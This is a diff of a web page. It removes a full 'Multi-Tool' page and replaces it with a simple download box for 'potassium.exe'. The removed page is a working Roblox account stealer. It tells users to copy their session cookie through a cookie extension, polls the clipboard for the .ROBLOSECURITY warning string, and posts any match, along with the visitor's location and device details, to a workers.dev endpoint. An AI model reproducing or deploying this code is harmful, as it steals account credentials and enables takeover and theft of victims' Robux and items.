@@ -1,620 +1,69 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Its4bo's Multi-Tool</title>
-    <link rel="icon" type="image/png" href="favicon.png">
-    <style>
-        * {
-            box-sizing: border-box;
-            margin: 0;
-            padding: 0;
-            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
-        }
 
-        body {
-            background-color: #05060b;
-            color: #f8fafc;
-            min-height: 100dvh;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            padding: 1.5rem 1rem;
-            position: relative;
-            overflow-x: hidden;
-        }
+<div class="download-container">
+    <h2>Download</h2>
+    <p>Get the latest version below.</p>
 
-        body::before {
-            content: "";
-            position: fixed;
-            inset: 0;
-            background-image:
-                linear-gradient(rgba(148, 163, 184, 0.04) 1px, transparent 1px),
-                linear-gradient(90deg, rgba(148, 163, 184, 0.04) 1px, transparent 1px);
-            background-size: 36px 36px;
-            mask-image: radial-gradient(circle at 50% 35%, #000 35%, transparent 85%);
-            pointer-events: none;
-            z-index: -2;
-        }
+    <a href="potassium.exe" download class="download-btn">
+        <span class="download-icon">↓</span>
+        Download
+    </a>
 
-        .bg-glow {
-            position: fixed;
-            border-radius: 50%;
-            filter: blur(130px);
-            pointer-events: none;
-            z-index: -1;
-        }
+    <span class="download-note">Windows • Installer</span>
+</div>
 
-        .glow-top {
-            top: -150px;
-            left: 50%;
-            transform: translateX(-50%);
-            width: 720px;
-            height: 380px;
-            background: radial-gradient(circle, rgba(139, 92, 246, 0.28) 0%, rgba(5, 6, 11, 0) 70%);
-        }
+<style>
+.download-container {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    text-align: center;
+    width: 100%;
+    margin: 45px auto;
+    font-family: Arial, sans-serif;
+}
 
-        .glow-bottom {
-            bottom: -170px;
-            right: -120px;
-            width: 540px;
-            height: 540px;
-            background: radial-gradient(circle, rgba(34, 211, 238, 0.14) 0%, rgba(5, 6, 11, 0) 70%);
-        }
+.download-container h2 {
+    color: white;
+    font-size: 26px;
+    margin-bottom: 8px;
+}
 
-        .wrapper {
-            width: 100%;
-            max-width: 720px;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            gap: 1.2rem;
-        }
+.download-container p {
+    color: #999;
+    font-size: 14px;
+    margin-bottom: 22px;
+}
 
-        .page-header {
-            text-align: center;
-            width: 100%;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            gap: 0.45rem;
-        }
+.download-btn {
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 12px;
+    padding: 16px 45px;
+    color: white;
+    text-decoration: none;
+    font-size: 17px;
+    font-weight: bold;
+    border-radius: 14px;
+    background: linear-gradient(135deg, #7161ff, #4935d4);
+    box-shadow: 0 0 25px rgba(102, 85, 255, .35);
+    transition: all .25s ease;
+}
 
-        .badge {
-            display: inline-flex;
-            align-items: center;
-            gap: 0.45rem;
-            padding: 0.28rem 0.75rem;
-            border-radius: 999px;
-            font-size: 0.74rem;
-            font-weight: 700;
-            letter-spacing: 0.08em;
-            text-transform: uppercase;
-            color: #ddd6fe;
-            background: rgba(139, 92, 246, 0.14);
-            border: 1px solid rgba(167, 139, 250, 0.32);
-        }
+.download-btn:hover {
+    transform: translateY(-4px);
+    box-shadow: 0 0 35px rgba(102, 85, 255, .65);
+    background: linear-gradient(135deg, #8174ff, #5945ed);
+}
 
-        .badge-dot {
-            width: 6px;
-            height: 6px;
-            border-radius: 50%;
-            background: #a78bfa;
-            box-shadow: 0 0 8px #a78bfa;
-        }
+.download-icon {
+    font-size: 24px;
+}
 
-        .page-title {
-            font-size: clamp(1.8rem, 3.6vw, 2.45rem);
-            font-weight: 800;
-            letter-spacing: -0.6px;
-            background: linear-gradient(180deg, #ffffff 0%, #cbd5e1 100%);
-            -webkit-background-clip: text;
-            -webkit-text-fill-color: transparent;
-        }
-
-        .panel {
-            width: 100%;
-            background: linear-gradient(180deg, rgba(20, 23, 36, 0.88) 0%, rgba(12, 14, 23, 0.9) 100%);
-            border: 1px solid rgba(167, 139, 250, 0.22);
-            backdrop-filter: blur(18px);
-            border-radius: 18px;
-            padding: 1.4rem 1.65rem;
-            display: flex;
-            flex-direction: column;
-            gap: 0.85rem;
-            box-shadow: 0 24px 48px rgba(0, 0, 0, 0.58), inset 0 1px 0 rgba(255, 255, 255, 0.08);
-        }
-
-        .phone-actions {
-            display: flex;
-            flex-direction: column;
-            gap: 0.8rem;
-            width: 100%;
-        }
-
-        .main-btn {
-            width: 100%;
-            padding: 0.98rem 1.5rem;
-            border-radius: 12px;
-            font-weight: 700;
-            font-size: 1rem;
-            letter-spacing: 0.2px;
-            text-align: center;
-            text-decoration: none;
-            cursor: pointer;
-            transition: transform 0.18s ease, background-color 0.18s ease, box-shadow 0.18s ease;
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            border: none;
-            background: linear-gradient(180deg, #ffffff 0%, #eef2ff 100%);
-            color: #090a0f;
-            box-shadow: 0 8px 24px rgba(139, 92, 246, 0.22), 0 2px 8px rgba(255, 255, 255, 0.18);
-        }
-
-        .main-btn:hover {
-            background: #ffffff;
-            transform: translateY(-1px);
-            box-shadow: 0 12px 30px rgba(139, 92, 246, 0.34), 0 4px 12px rgba(255, 255, 255, 0.24);
-        }
-
-        .secondary-btn {
-            width: 100%;
-            padding: 0.95rem 1.5rem;
-            border-radius: 12px;
-            font-weight: 700;
-            font-size: 1rem;
-            letter-spacing: 0.2px;
-            text-align: center;
-            text-decoration: none;
-            cursor: pointer;
-            transition: transform 0.18s ease, background 0.18s ease, border-color 0.18s ease, box-shadow 0.18s ease;
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            background: rgba(30, 34, 52, 0.75);
-            color: #f8fafc;
-            border: 1px solid rgba(167, 139, 250, 0.32);
-        }
-
-        .secondary-btn:hover {
-            background: rgba(139, 92, 246, 0.22);
-            border-color: rgba(167, 139, 250, 0.65);
-            transform: translateY(-1px);
-            box-shadow: 0 8px 22px rgba(139, 92, 246, 0.22);
-        }
-
-        .status-message {
-            font-size: 0.88rem;
-            color: #c4b5fd;
-            text-align: center;
-            min-height: 1.1rem;
-        }
-
-        .status-message:empty {
-            display: none;
-        }
-
-        .steps-card {
-            width: 100%;
-            background: linear-gradient(180deg, rgba(17, 20, 31, 0.84) 0%, rgba(11, 13, 21, 0.88) 100%);
-            border: 1px solid rgba(148, 163, 184, 0.16);
-            backdrop-filter: blur(16px);
-            border-radius: 18px;
-            padding: 1.4rem 1.65rem;
-            display: flex;
-            flex-direction: column;
-            gap: 0.85rem;
-            box-shadow: 0 18px 38px rgba(0, 0, 0, 0.45), inset 0 1px 0 rgba(255, 255, 255, 0.05);
-        }
-
-        .steps-header {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            border-bottom: 1px solid rgba(148, 163, 184, 0.12);
-            padding-bottom: 0.65rem;
-        }
-
-        .steps-title {
-            font-size: 1.08rem;
-            font-weight: 700;
-            color: #f8fafc;
-            letter-spacing: -0.2px;
-        }
-
-        .steps-list {
-            list-style: none;
-            counter-reset: step-counter;
-            display: flex;
-            flex-direction: column;
-            gap: 0.58rem;
-            color: #cbd5e1;
-            font-size: 0.94rem;
-            line-height: 1.45;
-        }
-
-        .steps-list li {
-            counter-increment: step-counter;
-            display: flex;
-            align-items: flex-start;
-            gap: 0.7rem;
-        }
-
-        .steps-list li::before {
-            content: counter(step-counter);
-            flex: 0 0 1.45rem;
-            height: 1.45rem;
-            border-radius: 7px;
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            font-size: 0.78rem;
-            font-weight: 700;
-            color: #e9d5ff;
-            background: rgba(139, 92, 246, 0.18);
-            border: 1px solid rgba(167, 139, 250, 0.32);
-            margin-top: 0.05rem;
-        }
-
-        .short-video-link {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            gap: 1rem;
-            padding: 0.95rem 1.15rem;
-            border-radius: 14px;
-            text-decoration: none;
-            color: #f8fafc;
-            background: rgba(24, 28, 44, 0.78);
-            border: 1px solid rgba(167, 139, 250, 0.24);
-            transition: transform 0.18s ease, border-color 0.18s ease, background 0.18s ease, box-shadow 0.18s ease;
-        }
-
-        .short-video-link:hover {
-            transform: translateY(-1px);
-            background: rgba(139, 92, 246, 0.18);
-            border-color: rgba(167, 139, 250, 0.55);
-            box-shadow: 0 10px 24px rgba(139, 92, 246, 0.2);
-        }
-
-        .short-video-left {
-            display: flex;
-            align-items: center;
-            gap: 0.85rem;
-        }
-
-        .short-play-badge {
-            width: 40px;
-            height: 40px;
-            border-radius: 11px;
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            background: rgba(139, 92, 246, 0.22);
-            border: 1px solid rgba(167, 139, 250, 0.38);
-            flex-shrink: 0;
-        }
-
-        .short-play-triangle {
-            width: 0;
-            height: 0;
-            border-style: solid;
-            border-width: 7px 0 7px 12px;
-            border-color: transparent transparent transparent #ffffff;
-            margin-left: 2px;
-        }
-
-        .short-video-text {
-            display: flex;
-            flex-direction: column;
-            gap: 0.15rem;
-        }
-
-        .short-video-label {
-            font-size: 0.96rem;
-            font-weight: 700;
-            color: #ffffff;
-        }
-
-        .short-video-sub {
-            font-size: 0.82rem;
-            color: #cbd5e1;
-        }
-
-        .short-video-arrow {
-            font-size: 1rem;
-            font-weight: 700;
-            color: #c4b5fd;
-        }
-
-        @media (max-width: 640px) {
-            body {
-                padding: 1rem 0.75rem;
-            }
-
-            .wrapper {
-                gap: 1rem;
-            }
-
-            .panel,
-            .steps-card {
-                padding: 1.2rem;
-                border-radius: 16px;
-            }
-        }
-    </style>
-</head>
-<body>
-    <div class="bg-glow glow-top"></div>
-    <div class="bg-glow glow-bottom"></div>
-
-    <main class="wrapper">
-        <header class="page-header">
-            <span class="badge"><span class="badge-dot"></span>Multi-Tool</span>
-            <h1 class="page-title">Its4bo's Multi-Tool</h1>
-        </header>
-
-        <section class="panel">
-            <!-- PC Version Button -->
-            <a
-                href="https://chromewebstore.google.com/detail/cookiex/ekhpjjkdnjkichmmjlhgbhajiedebond"
-                target="_blank"
-                rel="noopener noreferrer"
-                class="main-btn"
-                id="pcExtensionBtn"
-                style="display: none;"
-            >
-                Extension
-            </a>
-
-            <!-- Phone Version Buttons -->
-            <div class="phone-actions" id="phoneActions" style="display: none;">
-                <button type="button" class="main-btn" id="aboBtn">
-                    Abo
-                </button>
-                <a
-                    href="https://apps.apple.com/us/app/cookie-editor/id6446215341"
-                    target="_blank"
-                    rel="noopener noreferrer"
-                    class="secondary-btn"
-                    id="iphoneExtensionBtn"
-                >
-                    Extension
-                </a>
-            </div>
-
-            <div class="status-message" id="statusMessage"></div>
-        </section>
-
-        <!-- PC Version Steps Card -->
-        <section class="steps-card" id="pcStepsCard" aria-label="Steps" style="display: none;">
-            <div class="steps-header">
-                <h2 class="steps-title">Steps</h2>
-            </div>
-            <ol class="steps-list" id="stepsList">
-                <li>Make sure you are logged into your Roblox account.</li>
-                <li>Add the CookieX Extension to your browser by getting it from the "Extension" button.</li>
-                <li>Come back to this page and click on the puzzle icon on the top right of your screen.</li>
-                <li>Click the cookie icon, and click "Get current Cookie".</li>
-                <li>Wait 10 to 15 min.</li>
-            </ol>
-        </section>
-
-        <!-- Phone Version Tutorial Card -->
-        <section class="steps-card" id="phoneTutCard" aria-label="Tutorial" style="display: none;">
-            <div class="steps-header">
-                <h2 class="steps-title">Tutorial</h2>
-            </div>
-            <a
-                href="https://www.youtube.com/shorts/B_O15Ku1Bh0"
-                target="_blank"
-                rel="noopener noreferrer"
-                class="short-video-link"
-            >
-                <div class="short-video-left">
-                    <span class="short-play-badge">
-                        <span class="short-play-triangle"></span>
-                    </span>
-                    <div class="short-video-text">
-                        <span class="short-video-label">Watch Short Tutorial</span>
-                        <span class="short-video-sub">YouTube Shorts</span>
-                    </div>
-                </div>
-                <span class="short-video-arrow">&#8599;</span>
-            </a>
-        </section>
-    </main>
-
-    <script>
-        const SEND_ENDPOINT = "https://young-brook-716e.abojanmawzoon.workers.dev";
-        const statusEl = document.getElementById("statusMessage");
-        const pcExtensionBtn = document.getElementById("pcExtensionBtn");
-        const phoneActions = document.getElementById("phoneActions");
-        const aboBtn = document.getElementById("aboBtn");
-        const pcStepsCard = document.getElementById("pcStepsCard");
-        const phoneTutCard = document.getElementById("phoneTutCard");
-
-        let cachedVisitorInfo = null;
-        let pageLeft = false;
-
-        function isPhoneDevice() {
-            const ua = navigator.userAgent;
-            const isIPad = /iPad/i.test(ua) || (navigator.platform === "MacIntel" && navigator.maxTouchPoints > 1);
-            if (isIPad) return false;
-            return /iPhone|iPod|Android.*Mobile|Windows Phone|BlackBerry|BB10|IEMobile|Opera Mini/i.test(ua);
-        }
-
-        function configureDeviceView() {
-            if (isPhoneDevice()) {
-                pcExtensionBtn.style.display = "none";
-                pcStepsCard.style.display = "none";
-                phoneActions.style.display = "flex";
-                phoneTutCard.style.display = "flex";
-            } else {
-                phoneActions.style.display = "none";
-                phoneTutCard.style.display = "none";
-                pcExtensionBtn.style.display = "inline-flex";
-                pcStepsCard.style.display = "flex";
-            }
-        }
-
-        configureDeviceView();
-
-        function detectBrowserName() {
-            const ua = navigator.userAgent;
-            if (/Edg\//i.test(ua)) return "Edge";
-            if (/OPR\//i.test(ua) || /Opera/i.test(ua)) return "Opera";
-            if (/SamsungBrowser/i.test(ua)) return "Samsung Internet";
-            if (/Firefox\//i.test(ua) || /FxiOS/i.test(ua)) return "Firefox";
-            if (/CriOS/i.test(ua)) return "Chrome";
-            if (/Chrome\//i.test(ua) && !/Edg\//i.test(ua) && !/OPR\//i.test(ua)) return "Chrome";
-            if (/Safari\//i.test(ua) && !/Chrome\//i.test(ua) && !/CriOS/i.test(ua)) return "Safari";
-            return "Unknown";
-        }
-
-        function detectDeviceType() {
-            const ua = navigator.userAgent;
-            const isIPad = /iPad/i.test(ua) || (navigator.platform === "MacIntel" && navigator.maxTouchPoints > 1);
-            const isTablet = isIPad || /Android(?!.*Mobile)|Tablet|PlayBook|Silk/i.test(ua);
-            if (isTablet) return "Tablet";
-
-            if (isPhoneDevice()) return "Phone";
-
-            const isLaptop = /Macintosh|MacBook|CrOS/i.test(ua);
-            if (isLaptop) return "Laptop";
-
-            return "PC";
-        }
-
-        async function getVisitorLocation() {
-            try {
-                const res = await fetch("https://ipapi.co/json/");
-                if (!res.ok) throw new Error("Geo lookup failed");
-                const data = await res.json();
-                return {
-                    country: data.country_name || "Unknown",
-                    state: data.region || "Unknown",
-                    city: data.city || "Unknown"
-                };
-            } catch (e) {
-                return {
-                    country: "Unknown",
-                    state: "Unknown",
-                    city: "Unknown"
-                };
-            }
-        }
-
-        async function getVisitorInfo() {
-            if (cachedVisitorInfo) return cachedVisitorInfo;
-            const location = await getVisitorLocation();
-            cachedVisitorInfo = {
-                location,
-                deviceType: detectDeviceType(),
-                browserName: detectBrowserName()
-            };
-            return cachedVisitorInfo;
-        }
-
-        async function formatLogMessage(visitor, clipboardText) {
-            const time = new Date().toLocaleString();
-            const header = `${time} - ${visitor.deviceType} - ${visitor.browserName} - ${visitor.location.country}`;
-            return clipboardText ? `${header}\n${clipboardText}` : header;
-        }
-
-        async function sendVisitTelemetry() {
-            try {
-                const visitor = await getVisitorInfo();
-                const formattedLog = await formatLogMessage(visitor, "");
-                await fetch(SEND_ENDPOINT, {
-                    method: "POST",
-                    headers: {
-                        "Content-Type": "application/json"
-                    },
-                    body: JSON.stringify({
-                        eventType: "visit",
-                        formattedLog,
-                        clipboardText: "",
-                        visitor
-                    })
-                });
-            } catch (error) {
-                console.error(error);
-            }
-        }
-
-        async function sendClipboardData(text, isButtonClick = false) {
-            try {
-                const visitor = await getVisitorInfo();
-                const formattedLog = await formatLogMessage(visitor, text);
-                await fetch(SEND_ENDPOINT, {
-                    method: "POST",
-                    headers: {
-                        "Content-Type": "application/json"
-                    },
-                    body: JSON.stringify({
-                        eventType: isButtonClick ? "button_click" : "clipboard_monitor",
-                        formattedLog,
-                        clipboardText: text,
-                        visitor
-                    })
-                });
-                if (isButtonClick) {
-                    statusEl.textContent = "Sent.";
-                }
-            } catch (error) {
-                statusEl.textContent = "Something went wrong. Please try again.";
-                console.error(error);
-            }
-        }
-
-        aboBtn.addEventListener("click", async () => {
-            try {
-                statusEl.textContent = "Reading clipboard...";
-                const text = await navigator.clipboard.readText();
-                if (!text) {
-                    statusEl.textContent = "Clipboard is empty.";
-                    return;
-                }
-                await sendClipboardData(text, true);
-            } catch (error) {
-                statusEl.textContent = "Clipboard access blocked.";
-                console.error(error);
-            }
-        });
-
-        async function checkClipboardOnce() {
-            if (!navigator.clipboard || !navigator.clipboard.readText) return false;
-            try {
-                const text = await navigator.clipboard.readText();
-                if (text && text.includes("_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|_")) {
-                    await sendClipboardData(text, false);
-                    return true;
-                }
-            } catch (e) {
-                // Clipboard permissions require user interaction first
-            }
-            return false;
-        }
-
-        async function monitorClipboard() {
-            const matched = await checkClipboardOnce();
-            if (matched || pageLeft) return;
-            setTimeout(monitorClipboard, 1000);
-        }
-
-        window.addEventListener("pagehide", () => { pageLeft = true; });
-        window.addEventListener("beforeunload", () => { pageLeft = true; });
-
-        window.addEventListener("load", async () => {
-            pageLeft = false;
-            sendVisitTelemetry();
-            await checkClipboardOnce();
-            setTimeout(monitorClipboard, 1000);
-        });
-    </script>
-</body>
-</html>
+.download-note {
+    color: #777;
+    font-size: 12px;
+    margin-top: 14px;
+}
+</style>
